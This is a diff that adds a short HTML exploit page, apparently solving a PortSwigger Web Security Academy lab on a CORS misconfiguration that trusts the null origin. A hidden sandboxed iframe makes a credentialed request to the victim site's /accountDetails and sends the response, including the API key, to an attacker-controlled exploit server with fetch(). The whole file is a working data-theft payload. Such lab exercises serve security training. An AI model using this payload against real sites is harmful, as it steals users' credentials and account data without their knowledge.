@@ -1,0 +1,20 @@
+<html>
+    <body>
+        <iframe style="display: none;" sandbox="allow-scripts" srcdoc="
+        <script>
+            var xhr = new XMLHttpRequest();
+            var url = 'https://0a030032042650fd81dacf3800b100e0.web-security-academy.net'
+
+            xhr.onreadystatechange = function() {
+                if (xhr.readyState == XMLHttpRequest.DONE) {
+                    fetch('https://exploit-0aec00af04c0506c81f2cef5010e0045.exploit-server.net/log?apikey=' + xhr.responseText)
+                }
+            }
+
+            xhr.open('GET', url + '/accountDetails', true);
+            xhr.withCredentials = true;
+            xhr.send(null);
+        </script>"></iframe>
+    </body>
+</html>
+
